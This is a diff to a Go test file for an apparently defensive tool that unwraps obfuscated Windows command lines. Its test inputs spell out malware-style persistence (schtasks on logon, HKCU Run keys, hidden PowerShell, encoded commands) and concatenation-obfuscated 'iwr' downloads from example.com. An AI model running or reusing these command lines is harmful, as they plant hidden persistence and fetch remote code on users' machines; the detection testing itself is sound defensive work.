@@ -37,6 +37,7 @@ func TestRunLauncherRest(t *testing.T) {
 	b := encoded(persist)
 	found := `[encoded-command (utf-16le): "` + persist + `"]`
 	url := []string{"http://example.com/p"}
+	const nested = `[launcher (ps): "iwr ('ht'+'tp://example.com/5')"][fold: "iwr 'http://example.com/5'"]`
 	checkLaunch(t, []launchCase{
 		{`cmd /c "schtasks /create /sc onlogon /tn U /tr "powershell -w hidden -enc ` + b + `" /f & powershell -c Start-ScheduledTask U"`,
 			found + `[launcher (cmd): "Start-ScheduledTask U"]`, url},
@@ -49,11 +50,11 @@ func TestRunLauncherRest(t *testing.T) {
 		{`cmd /c "set u=('ht'+'tp://example.com/3')& powershell -c Get-Date"`,
 			`[fold: "set u= 'http://example.com/3'"][launcher (cmd): "Get-Date"]`, []string{"example.com", "http://example.com/3"}},
 		{`cmd /c "reg add HKCU\Run /d "powershell -c iwr ('ht'+'tp://example.com/5')" /f & powershell -c Get-Date"`,
-			`[string-concat: "reg add HKCU\\Run /d \"powershell -c iwr ('http://example.com/5')\" /f"][launcher (cmd): "Get-Date"]`,
+			nested + `[launcher (cmd): "Get-Date"]`,
 			[]string{"example.com", "http://example.com/5"}},
 		{`cmd /c "schtasks /create /tr "powershell -c iwr ('ht'+'tp://example.com/5')" & echo ('ht'+'tp://example.com/6')>a & powershell -c Get-Date"`,
 			`[fold: "schtasks /create /tr \"powershell -c iwr ('ht'+'tp://example.com/5')\"\necho 'http://example.com/6' >a"]` +
-				`[string-concat: "schtasks /create /tr \"powershell -c iwr ('http://example.com/5')\""][launcher (cmd): "Get-Date"]`,
+				nested + `[launcher (cmd): "Get-Date"]`,
 			[]string{"example.com", "http://example.com/5", "http://example.com/6"}},
 		// These are scripts of their own.
 		{`cmd /c "if not exist C:\x powershell -enc ` + b + ` & powershell -c Get-Date"`,
@@ -92,5 +93,19 @@ func TestRunLauncherReview(t *testing.T) {
 		{`powershell -c $x='Write-Host a' & powershell -c iex $x`, `[launcher (ps): "$x='Write-Host a'\niex $x"]`, nil},
 		{`powershell -enc ` + a + ` & powershell -enc ` + b,
 			`[launcher (ps): "-enc ` + a + `\n-enc ` + b + `"][encoded-command (utf-16le): "Get-Date\nGet-Host"]`, nil},
+	})
+}
+
+// TestRunQuotedLauncher: a command line that is the value of an option is run
+// too, if only later.
+func TestRunQuotedLauncher(t *testing.T) {
+	const layers = `[launcher (ps): "iwr ('ht'+'tp://example.com/5')"][fold: "iwr 'http://example.com/5'"]`
+	url := []string{"example.com", "http://example.com/5"}
+	checkLaunch(t, []launchCase{
+		{`schtasks /create /tn U /tr "powershell -w hidden -c iwr ('ht'+'tp://example.com/5')" /f`, layers, url},
+		{`schtasks /create /tn U /tr 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -c iwr (''ht''+''tp://example.com/5'')' /f`, layers, url},
+		{`iex 'ls'; schtasks /create /tr "powershell -c iwr ('ht'+'tp://example.com/5')"`, layers + `[iex: "ls"]`, url},
+		{`schtasks /create /tn Backup /tr "powershell -File C:\backup.ps1" /sc daily`, ``, nil},
+		{`Write-Host "powershell -c iwr ('ht'+'tp://example.com/5') loads it"`, ``, []string{"example.com"}},
 	})
 }
